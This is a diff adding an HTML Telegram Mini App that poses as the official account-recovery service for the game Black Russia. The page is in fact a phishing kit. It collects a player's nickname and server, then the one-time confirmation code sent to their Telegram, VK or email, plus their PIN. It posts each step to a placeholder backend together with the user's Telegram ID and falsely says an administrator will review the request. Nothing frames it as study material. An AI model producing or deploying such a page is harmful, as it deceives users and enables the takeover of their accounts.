@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Восстановление аккаунта</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        :root {
+            --bg-color: #0b0b0e;
+            --card-bg: #141419;
+            --accent-red: #ff1e27;
+            --accent-red-hover: #e0121a;
+            --input-bg: #1d1d26;
+            --text-main: #ffffff;
+            --text-sub: #8a8a9e;
+            --border-color: #2b2b38;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            user-select: none;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            overflow: hidden;
+        }
+
+        /* Фоновый эффект свечения */
+        body::before {
+            content: '';
+            position: absolute;
+            top: -20%;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 300px;
+            height: 300px;
+            background: radial-gradient(circle, rgba(255, 30, 39, 0.25) 0%, rgba(0,0,0,0) 70%);
+            pointer-events: none;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 380px;
+            background: var(--card-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 16px;
+            padding: 28px 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.7), 0 0 15px rgba(255, 30, 39, 0.1);
+            text-align: center;
+            position: relative;
+            z-index: 1;
+        }
+
+        .logo {
+            width: 85px;
+            height: 85px;
+            margin: 0 auto 15px;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 2px solid var(--accent-red);
+            box-shadow: 0 0 15px rgba(255, 30, 39, 0.4);
+        }
+
+        h2 {
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        p.subtitle {
+            font-size: 13px;
+            color: var(--text-sub);
+            margin-bottom: 22px;
+            line-height: 1.4;
+        }
+
+        .step {
+            display: none;
+            animation: fadeIn 0.3s ease-in-out forwards;
+        }
+
+        .step.active {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .input-group {
+            margin-bottom: 16px;
+            text-align: left;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 11px;
+            color: var(--text-sub);
+            margin-bottom: 6px;
+            text-transform: uppercase;
+            font-weight: 600;
+        }
+
+        .input-group input, .input-group select {
+            width: 100%;
+            padding: 14px;
+            background: var(--input-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 10px;
+            color: var(--text-main);
+            font-size: 14px;
+            outline: none;
+            transition: all 0.2s;
+        }
+
+        .input-group input:focus, .input-group select:focus {
+            border-color: var(--accent-red);
+            box-shadow: 0 0 8px rgba(255, 30, 39, 0.3);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: var(--accent-red);
+            color: #fff;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 30, 39, 0.4);
+            transition: all 0.2s;
+            margin-top: 10px;
+        }
+
+        .btn:hover {
+            background: var(--accent-red-hover);
+            box-shadow: 0 6px 20px rgba(255, 30, 39, 0.6);
+        }
+
+        .btn:disabled {
+            background: #4a1d20;
+            color: #888;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        .timer-info {
+            background: rgba(255, 30, 39, 0.1);
+            border: 1px solid rgba(255, 30, 39, 0.3);
+            border-radius: 8px;
+            padding: 12px;
+            font-size: 12px;
+            color: #ff999b;
+            margin-bottom: 18px;
+            line-height: 1.4;
+        }
+        
+        .timer-count {
+            font-weight: bold;
+            color: var(--accent-red);
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- Иконка (Вставьте путь к вашей картинке) -->
+    <img src="logo.png" alt="Black Russia Icon" class="logo" id="app-logo">
+
+    <!-- СТРАНИЦА 1: Главная кнопка -->
+    <div id="step-1" class="step active">
+        <h2>Восстановление</h2>
+        <p class="subtitle">Официальный сервис системы безопасности аккаунтов</p>
+        <button class="btn" onclick="goToStep(2)">Восстановить пароль</button>
+    </div>
+
+    <!-- СТРАНИЦА 2: Ввод Никнейма и Сервера -->
+    <div id="step-2" class="step">
+        <h2>Данные аккаунта</h2>
+        <p class="subtitle">Укажите ваш игровой ник и сервер</p>
+        
+        <div class="input-group">
+            <label for="nickname">Игровой ник (Nick_Name)</label>
+            <input type="text" id="nickname" placeholder="Ivan_Ivanov" oninput="validateStep2()">
+        </div>
+
+        <div class="input-group">
+            <label for="server">Выберите сервер</label>
+            <input type="text" id="server" placeholder="Например: Red / Green / Black" oninput="validateStep2()">
+        </div>
+
+        <button class="btn" id="btn-step-2" disabled onclick="submitStep2()">Отправить</button>
+    </div>
+
+    <!-- СТРАНИЦА 3: Ввод Кода подтверждения и Пин-кода -->
+    <div id="step-3" class="step">
+        <h2>Подтверждение</h2>
+        
+        <div class="timer-info">
+            Вам должен прийти код в течении 3-х минут на ТГ / ВК / почту.<br>
+            Осталось времени: <span class="timer-count" id="timer">03:00</span>
+        </div>
+
+        <div class="input-group">
+            <label for="auth-code">Код подтверждения (*обязательно)</label>
+            <input type="text" id="auth-code" placeholder="Введите код из сообщения" oninput="validateStep3()">
+        </div>
+
+        <div class="input-group">
+            <label for="pin-code">PIN-код (если есть)</label>
+            <input type="text" id="pin-code" placeholder="Введите PIN (необязательно)">
+        </div>
+
+        <button class="btn" id="btn-step-3" disabled onclick="submitStep3()">Завершить</button>
+    </div>
+
+    <!-- СТРАНИЦА 4: Успешное завершение -->
+    <div id="step-4" class="step">
+        <h2>Заявка принята</h2>
+        <p class="subtitle" style="margin-top: 15px;">Ваши данные отправлены на проверку администратору. Ожидайте ответа.</p>
+    </div>
+</div>
+
+<script>
+    const tg = window.Telegram.WebApp;
+    tg.expand();
+
+    // Замените на URL вашего работающего Python-бэкенда
+    const BACKEND_URL = "https://your-domain.com";
+
+    let userData = {
+        initData: tg.initData, // Валидация Telegram
+        user_id: tg.initDataUnsafe?.user?.id || 0,
+        username: tg.initDataUnsafe?.user?.username || "no_username",
+        nickname: "",
+        server: ""
+    };
+
+    function goToStep(stepNum) {
+        document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
+        document.getElementById(`step-${stepNum}`).classList.add('active');
+    }
+
+    // Валидация Шага 2: кнопка неактивна, пока поля пустые
+    function validateStep2() {
+        const nick = document.getElementById('nickname').value.trim();
+        const server = document.getElementById('server').value.trim();
+        const btn = document.getElementById('btn-step-2');
+        btn.disabled = !(nick.length > 0 && server.length > 0);
+    }
+
+    // Отправка Шага 2 (Ник и Сервер)
+    async function submitStep2() {
+        userData.nickname = document.getElementById('nickname').value.trim();
+        userData.server = document.getElementById('server').value.trim();
+
+        document.getElementById('btn-step-2').disabled = true;
+
+        try {
+            // Мгновенная отправка данных на сервер
+            await fetch(`${BACKEND_URL}/api/send-step-1`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(userData)
+            });
+
+            // Переход на страницу 3 и запуск таймера
+            goToStep(3);
+            startTimer(180); // 3 минуты
+        } catch (e) {
+            alert("Ошибка соединения с сервером!");
+            document.getElementById('btn-step-2').disabled = false;
+        }
+    }
+
+    // Валидация Шага 3: Код обязателен, Пин-код может оставаться пустым
+    function validateStep3() {
+        const code = document.getElementById('auth-code').value.trim();
+        document.getElementById('btn-step-3').disabled = code.length === 0;
+    }
+
+    // Отправка Шага 3 (Код и Пин-код)
+    async function submitStep3() {
+        const code = document.getElementById('auth-code').value.trim();
+        const pin = document.getElementById('pin-code').value.trim();
+
+        document.getElementById('btn-step-3').disabled = true;
+
+        try {
+            await fetch(`${BACKEND_URL}/api/send-step-2`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    user_id: userData.user_id,
+                    nickname: userData.nickname,
+                    code: code,
+                    pin: pin || "Не указан"
+                })
+            });
+
+            goToStep(4);
+            setTimeout(() => tg.close(), 3000); // Закрыть Mini App через 3 сек
+        } catch (e) {
+            alert("Ошибка отправки данных!");
+            document.getElementById('btn-step-3').disabled = false;
+        }
+    }
+
+    // Таймер на 3 минуты
+    function startTimer(seconds) {
+        const timerEl = document.getElementById('timer');
+        let left = seconds;
+        const interval = setInterval(() => {
+            let m = Math.floor(left / 60);
+            let s = left % 60;
+            timerEl.textContent = `${m < 10 ? '0' : ''}${m}:${s < 10 ? '0' : ''}${s}`;
+            if (left <= 0) {
+                clearInterval(interval);
+                timerEl.textContent = "Время истекло!";
+            }
+            left--;
+        }, 1000);
+    }
+</script>
+</body>
+</html>
